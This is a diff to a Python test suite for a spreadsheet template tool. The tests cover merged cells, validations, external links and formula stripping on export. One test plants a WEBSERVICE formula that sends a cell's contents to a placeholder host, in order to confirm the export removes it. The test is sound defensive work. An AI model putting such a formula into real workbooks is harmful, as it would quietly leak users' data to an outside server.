@@ -43,9 +43,9 @@ def module():
     return importlib.import_module('ontology_poc_generator.case_template')
 
 
-def demo_template(headers=HEADERS, macros=False) -> bytes:
+def demo_template(headers=HEADERS, macros=False, more=None, cached=None) -> bytes:
     """An invented lab's template: a cover, the case sheet (a title line, a blank line, the header, two example rows, the first id a formula) and a revision
-    history with one row."""
+    history with one row. `more(book)` changes it before it is saved; `cached` ({formula text: value}) writes the value Excel would have saved for a formula."""
     book = openpyxl.Workbook()
     cover = book.active
     cover.title = 'Cover'
@@ -62,8 +62,19 @@ def demo_template(headers=HEADERS, macros=False) -> bytes:
     history = book.create_sheet('Revision history')
     history.append(['Version', 'Date', 'Author', 'Change'])
     history.append(['A', '2026-01-05', 'Q. Engineer', 'First issue'])
+    if more:
+        more(book)
     out = io.BytesIO()
     book.save(out)
+    if cached:
+        packed = io.BytesIO()
+        with zipfile.ZipFile(io.BytesIO(out.getvalue())) as made, zipfile.ZipFile(packed, 'w') as kept:
+            for item in made.infolist():
+                data = made.read(item)
+                for formula, value in cached.items():
+                    data = data.replace(f'<f>{formula}</f><v />'.encode(), f'<f>{formula}</f><v>{value}</v>'.encode())
+                kept.writestr(item, data)
+        out = packed
     if not macros:
         return out.getvalue()
     packed = io.BytesIO()
@@ -72,6 +83,15 @@ def demo_template(headers=HEADERS, macros=False) -> bytes:
             kept.writestr(item, made.read(item))
         kept.writestr('xl/vbaProject.bin', b'not really a macro project')
     return packed.getvalue()
+
+
+def add_external_link(book) -> None:
+    """A link to another workbook, as Excel keeps one (xl/externalLinks)."""
+    from openpyxl.packaging.relationship import Relationship
+    from openpyxl.workbook.external_link.external import ExternalBook, ExternalLink
+    link = ExternalLink(externalBook=ExternalBook(id='rId1'))
+    link.file_link = Relationship(type='externalLinkPath', Target='http://example.invalid/prices.xlsx', TargetMode='External', Id='rId1')
+    book._external_links.append(link)
 
 
 def b64(data: bytes) -> str:
@@ -180,6 +200,22 @@ class TemplateTests(TemplateCase):
         self.update(moved, {'No such column': 'title'}, status=400)
         self.update(moved, {}, use='keep', status=400)   # no sheet would take the cases
 
+    def test_a_header_merged_down_into_the_rows_below_it_or_too_long_is_refused_by_name(self):
+        self.begin()
+        said = self.upload(demo_template(more=lambda b: b['Test cases'].merge_cells('F3:F4')), status=400, headers=EN)['error']
+        self.assertIn('F3:F4', said)
+        long = HEADERS[:-1] + ['x' * 201]
+        said = self.upload(demo_template(headers=long), status=400, headers=EN)['error']
+        self.assertIn('I3', said)
+        self.assertIn('200', said)
+        self.upload(demo_template(more=lambda b: b['Test cases'].merge_cells('A1:I1')))   # a title merged across the header's width is fine
+
+    def test_the_upload_lists_formula_cells_with_their_text_and_external_links(self):
+        self.begin()
+        made = self.upload(demo_template(more=add_external_link))
+        self.assertEqual(made['external_links'], ['http://example.invalid/prices.xlsx'])
+        self.assertIn({'sheet': 'Test cases', 'cell': 'A4', 'formula': '=ROW()-3'}, made['formulas'])
+
     def test_a_viewer_and_a_token_do_not_confirm_a_template(self):
         self.begin()
         self.assertIn(f'{TEMPLATES}/confirm', access.PERSON_ONLY_POSTS)
@@ -243,7 +279,7 @@ class ExportTests(TemplateCase):
         label = {r[1]: r[4] for r in provenance[1:]}
         at = 3 + [r[0] for r in written].index(slow_case['id']) + 1
         self.assertEqual((label[f'A{at}'], label[f'B{at}'], label[f'C{at}'], label[f'F{at}'], label[f'G{at}']),
-                         ('drafted', 'drafted', 'cited clause', 'default', 'left empty'))
+                         ('code', 'drafted', 'cited clause', 'default', 'left empty'))   # the id is code's: AI-001, AI-002, ...
         positive = 3 + [r[0] for r in written].index(next(c['id'] for c in made['cases'] if c['purpose'] == R11_POSITIVE['purpose'])) + 1
         self.assertEqual(label[f'F{positive}'], 'cited clause')
         self.assertEqual(len(provenance) - 1, len(written) * len(HEADERS))   # every cell of every case row
@@ -264,6 +300,91 @@ class ExportTests(TemplateCase):
         self.assertEqual(status, 200)
         cell = openpyxl.load_workbook(io.BytesIO(data))['Test cases']['B4']
         self.assertEqual((cell.value, cell.data_type), ('=HYPERLINK("http://example.invalid","x")', 's'))
+
+    def test_every_case_cell_is_written_when_example_cells_are_merged(self):
+        """The repro: C4:D4 merged on an example row; deleting rows leaves the range, so D4 of the first case would be a merged cell nothing is written to."""
+        made = self.draft_set()
+        merged = demo_template(more=lambda b: (b['Test cases'].merge_cells('C4:D4'), b['Test cases'].merge_cells('A1:I1')))
+        self.ready(merged)
+        status, _, data = self.export(made['id'])
+        self.assertEqual(status, 200, data)
+        book = openpyxl.load_workbook(io.BytesIO(data))
+        sheet = book['Test cases']
+        self.assertEqual([str(r) for r in sheet.merged_cells.ranges], ['A1:I1'])   # the title stays merged; nothing below the header is
+        provenance = rows_of(book['OntoPoc provenance'])[1:]
+        case_cells = [r for r in provenance if r[0] == 'Test cases']
+        self.assertEqual(len(case_cells), len(made['cases']) * len(HEADERS))
+        by_id = {c['id']: c for c in made['cases']}
+        for _, ref, case_id, column, label, _ in case_cells:
+            cell = sheet[ref]
+            self.assertIsInstance(cell, openpyxl.cell.cell.Cell, ref)   # never a MergedCell
+            if column == 'Requirement':
+                self.assertEqual((cell.value, label), (', '.join(by_id[case_id]['clauses']), 'cited clause'), ref)
+            if column == 'Preconditions':
+                self.assertEqual((cell.value, label), ('pump_state=Standby', 'drafted'), ref)
+            if column in ('Case ID', 'Title', 'Expected result'):
+                self.assertTrue(cell.value, ref)
+            if label == 'left empty':
+                self.assertIsNone(cell.value, ref)
+
+    def test_tables_validations_and_formats_on_the_example_rows_cover_the_written_rows(self):
+        """Ranges on the example rows stretch over the rows written; a validation or a format whose formula is not a plain value (a number or a quoted
+        text) is dropped, as the export writes no formula."""
+        from openpyxl.formatting.rule import CellIsRule, FormulaRule
+        from openpyxl.worksheet.datavalidation import DataValidation
+        from openpyxl.worksheet.table import Table
+
+        def more(book):
+            sheet = book['Test cases']
+            sheet['A4'] = 'TC-001'   # a table's rows hold no formula here
+            sheet.add_table(Table(displayName='Cases', ref='A3:I5'))
+            plain = DataValidation(type='list', formula1='"High,Medium,Low"')
+            plain.add('G4:G5')
+            sheet.add_data_validation(plain)
+            looked_up = DataValidation(type='list', formula1='INDIRECT("Lists")')
+            looked_up.add('B4:B5')
+            sheet.add_data_validation(looked_up)
+            sheet.conditional_formatting.add('I4:I5', CellIsRule(operator='greaterThan', formula=['0']))
+            sheet.conditional_formatting.add('A4:A5', FormulaRule(formula=['ISNUMBER(A4)']))
+        made = self.draft_set()
+        self.ready(demo_template(more=more))
+        status, _, data = self.export(made['id'])
+        self.assertEqual(status, 200, data)
+        sheet = openpyxl.load_workbook(io.BytesIO(data))['Test cases']
+        last = 3 + len(made['cases'])
+        self.assertEqual(sheet.tables['Cases'].ref, f'A3:I{last}')
+        self.assertEqual([(v.formula1, str(v.sqref)) for v in sheet.data_validations.dataValidation], [('"High,Medium,Low"', f'G4:G{last}')])
+        self.assertEqual([(str(cf.sqref), [r.type for r in cf.rules]) for cf in sheet.conditional_formatting], [(f'I4:I{last}', ['cellIs'])])
+
+    def test_no_formula_reaches_the_export_and_no_external_link(self):
+        """The Leader's decision: the export writes no formula at all. A formula in a kept sheet becomes the value Excel saved for it, or nothing, and is
+        counted in the provenance sheet; external links are removed."""
+        def more(book):
+            book['Revision history']['E1'] = '=WEBSERVICE("http://example.invalid/?q="&\'Test cases\'!B4)'
+            book['Cover']['C3'] = '=1+41'
+            add_external_link(book)
+        made = self.draft_set()
+        self.ready(demo_template(more=more, cached={'1+41': '42'}))
+        status, _, data = self.export(made['id'])
+        self.assertEqual(status, 200, data)
+        with zipfile.ZipFile(io.BytesIO(data)) as packed:
+            names = packed.namelist()
+            sheets = {n: packed.read(n) for n in names if n.startswith('xl/worksheets/') and n.endswith('.xml')}
+        self.assertFalse([n for n in names if 'externallink' in n.lower()])
+        self.assertEqual([n for n, xml in sheets.items() if b'<f>' in xml or b'<f ' in xml], [])
+        book = openpyxl.load_workbook(io.BytesIO(data))
+        self.assertEqual((book['Cover']['C3'].value, book['Revision history']['E1'].value), (42, None))
+        replaced = {(r[0], r[1]): r[4] for r in rows_of(book['OntoPoc provenance'])[1:]}
+        self.assertEqual((replaced[('Cover', 'C3')], replaced[('Revision history', 'E1')]), ('formula, saved value kept', 'formula, removed'))
+        note = {r[0]: r[1] for r in rows_of(book['OntoPoc note']) if r and r[0]}
+        self.assertEqual(note['Formulas'], '2 replaced by their saved value or removed; 1 external link removed')
+
+    def test_a_set_number_too_long_is_not_found_not_a_server_error(self):
+        made = self.draft_set()
+        self.ready()
+        self.assertEqual(self.export('9' * 25)[0], 404)
+        self.ok(self.bob.get(f'{SETS}?id={"9" * 25}'), 404)
+        self.assertEqual(self.export(made['id'])[0], 200)
 
     def test_the_export_is_for_a_builder_no_rule_limits(self):
         made = self.draft_set()
